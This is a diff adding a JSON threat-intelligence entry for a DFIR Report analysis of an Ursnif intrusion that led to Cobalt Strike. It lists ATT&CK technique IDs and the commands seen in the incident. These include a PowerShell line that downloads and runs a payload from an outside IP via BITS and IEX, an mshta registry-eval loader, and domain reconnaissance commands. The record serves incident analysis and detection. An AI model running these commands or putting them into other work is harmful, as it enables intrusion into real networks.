@@ -1,0 +1,229 @@
+{
+ "id": "2023-01-09-dfir-report-unwrapping-ursnifs-gifts",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Unwrapping Ursnifs Gifts",
+ "url": "https://thedfirreport.com/2023/01/09/unwrapping-ursnifs-gifts/",
+ "published": "2023-01-09",
+ "summary": "In late August 2022, we investigated an incident involving Ursnif malware, which resulted in Cobalt Strike being deployed. This was followed by the threat actors moving laterally throughout the environment using an admin account. The Ursnif malware family (also commonly referred to as Gozi or ISFB) is one of the oldest banking trojans still active […]",
+ "techniques": [
+  "T1003",
+  "T1218.005",
+  "T1059.005",
+  "T1027.004",
+  "T1197",
+  "T1555",
+  "T1003.001",
+  "T1082",
+  "T1057",
+  "T1482",
+  "T1553.005",
+  "T1204.002",
+  "T1124",
+  "T1033",
+  "T1018",
+  "T1021.001",
+  "T1047",
+  "T1087.002",
+  "T1055",
+  "T1055.004",
+  "T1547.001",
+  "T1219",
+  "T1071.001",
+  "T1570",
+  "T1041"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\mshta.exe\" \"about:<hta:application><script>Cxak='wscript.shell';resizeTo(0,2);eval(new ActiveXObject(Cxak).regread('HKCU\\\\\\Software\\\\AppDataLow\\\\Software\\\\Microsoft\\\\472A62F9-FA62-1196-3C6B-CED530CFE2D9\\\\\\ActiveDevice'));if(!window.flag)close()</script>\"",
+   "program": "mshta.exe",
+   "truncated": true,
+   "section": "Ursnif Malware"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\syswow64\\cmd.exe\" /C pause dll mail, ,",
+   "program": "cmd.exe",
+   "section": "Ursnif Malware"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -nop -c \"start-job { param($a) Import-Module BitsTransfer; $d = $env:temp + '\\' + [System.IO.Path]::GetRandomFileName(); Start-BitsTransfer -Source 'http://193.201.9.199:80/a' -Destination $d; $t = [IO.File]::ReadAllText($d); Remove-Item $d; IEX $t } -Argument 0 | wait-job | Receive-Job\"",
+   "program": "powershell.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "tasklist.exe /SVC >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\" cmd /C \"echo -------- >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\" cmd /C \"driverquery.exe >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\" cmd /C \"echo -------- >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\" cmd /C \"reg.exe",
+   "program": "tasklist.exe",
+   "truncated": true,
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\rundll32.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\lsass.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SYSTEM32\\ntdll.dll",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\KERNELBASE.dll",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\taskmgr.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\NOTEPAD.EXE",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"wmic computersystem get domain |more > C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"systeminfo.exe > C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"net view >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"nslookup 127.0.0.1 >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"tasklist.exe /SVC >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"reg.exe query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\" /s >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"nltest /domain_trusts >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"net config workstation >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"nltest /domain_trusts /all_trusts >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"net view /all /domain >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C \"net view /all >> C:\\Users\\<REDACTED>\\AppData\\Local\\Temp\\BD2C.bin1\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Ursnif related discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "whoami /groups",
+   "program": "whoami.exe",
+   "section": "Manual discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user <REDACTED>",
+   "program": "net.exe",
+   "truncated": true,
+   "section": "Manual discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell Get-ADComputer -Filter * -Properties Name,Operatingsystem, OperatingSystemVersion, OperatingSystemServicePack,IPv4Address >> log2.txt",
+   "program": "powershell.exe",
+   "section": "Manual discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\NOTEPAD.EXE\" C:\\Users\\USER\\Desktop\\New Text Document.txt",
+   "program": "notepad.exe",
+   "section": "Impact"
+  }
+ ]
+}
